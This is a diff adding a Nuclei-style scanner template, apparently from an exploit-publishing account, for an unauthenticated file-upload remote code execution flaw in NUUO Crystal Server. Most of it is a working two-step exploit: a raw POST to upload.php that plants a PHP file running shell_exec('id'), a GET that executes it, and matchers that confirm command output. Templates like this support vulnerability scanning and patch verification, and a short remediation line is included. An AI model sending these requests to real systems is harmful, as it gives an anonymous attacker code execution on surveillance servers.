@@ -1,0 +1,79 @@
+id: nuuo-unauth-rce
+name: NUUO Crystal Server - Unauthenticated File Upload Remote Code Execution
+author: Exploit-Garbage
+severity: critical
+description: NUUO Crystal Server 3.19.0.85 exposes an unauthenticated file upload handler at upload.php that echoes the client-supplied multipart filename and passes it directly to copy() as the destination, with no authentication, extension, MIME or path validation. An anonymous POST writes an attacker-named PHP file into the served document root, and a single GET triggers the lighttpd fastcgi mapping to execute it, yielding remote code execution as the product's PHP service account.
+tags:
+- nuuo
+- upload
+- file-upload
+- rce
+- unauth
+- vrm
+- cctv
+- intrusive
+- nuclei
+references:
+- https://0day-rubbish.com/blog/nuuo-crystal-server-unauth-upload-php-webroot-write-rce
+- https://github.com/Exploit-Garbage/0day-Rubbish
+info:
+  cwe-id: CWE-434
+  cvss-score: 9.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+  remediation: 'Restrict access to upload.php, require authentication, and enforce extension, MIME and destination-path validation on uploads. Apply vendor updates when available.
+
+    '
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+variables:
+  randstr_1: fIMcnONcDVTMrro9
+  randstr_2: bh7niliESY45oYem
+  randstr_3: zPWEf9ozDCWXbUjR
+requests:
+- raw:
+  - 'POST /upload.php HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: multipart/form-data; boundary=----fIMcnONcDVTMrro9
+
+
+    ------fIMcnONcDVTMrro9
+
+    Content-Disposition: form-data; name="userfile"; filename="bh7niliESY45oYem.php"
+
+    Content-Type: application/octet-stream
+
+
+    <?php echo ''zPWEf9ozDCWXbUjR''; echo shell_exec(''id''); ?>
+
+    ------fIMcnONcDVTMrro9--'
+  redirects: false
+- raw:
+  - 'GET /bh7niliESY45oYem.php HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - zPWEf9ozDCWXbUjR
+  - type: regex
+    regex:
+    - (?-ms:uid=[0-9]+\([a-zA-Z0-9_.-]+\))
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    condition: and
+    dsl:
+    - (status_code_1 == 200)
+  extractors:
+  - type: regex
+    group: 0
+    regex:
+    - (?-ms:uid=[0-9]+\(.+?\) gid=[0-9]+\(.+?\)[^\r\n<]*)
